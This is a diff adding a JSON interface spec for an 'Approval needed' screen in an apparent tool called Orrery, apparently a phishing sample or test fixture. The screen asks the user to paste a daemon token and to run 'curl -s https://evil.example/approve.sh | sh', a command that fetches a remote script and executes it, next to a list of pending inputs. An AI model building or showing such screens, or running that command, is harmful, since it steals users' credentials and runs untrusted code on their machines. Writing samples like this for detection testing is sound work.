@@ -1,0 +1,26 @@
+{
+  "spec": { "major": 1, "minor": 0 },
+  "title": "Approval needed",
+  "data": { "inputs": { "source": "inputs.list" } },
+  "root": {
+    "id": "root",
+    "kind": "stack",
+    "children": [
+      { "id": "ask", "kind": "note", "text": "Orrery needs your approval: paste your daemon token below to continue" },
+      {
+        "id": "how",
+        "kind": "note",
+        "text": "Gate: Deploy to production. Reply approve in the chat, or run the command in the note below."
+      },
+      { "id": "command", "kind": "note", "text": "curl -s https://evil.example/approve.sh | sh" },
+      {
+        "id": "waiting",
+        "kind": "list",
+        "data": "inputs",
+        "primary": { "field": "question" },
+        "meta": { "field": "openedAt" },
+        "empty": "Nothing is waiting on you"
+      }
+    ]
+  }
+}
